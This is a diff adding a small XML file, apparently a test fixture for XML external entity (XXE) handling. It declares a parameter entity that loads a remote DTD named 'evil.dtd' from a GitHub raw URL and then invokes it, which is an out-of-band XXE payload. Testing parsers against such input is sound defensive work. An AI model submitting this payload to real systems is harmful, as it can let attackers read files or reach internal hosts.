@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY % dtd SYSTEM "https://raw.githubusercontent.com/Chooter/xxe-dtd/main/evil.dtd">
+  %dtd;
+]>
+<Attributes>
+  <subject>ext-dtd-test</subject>
+  <REF>xxe-ext-ref</REF>
+</Attributes>
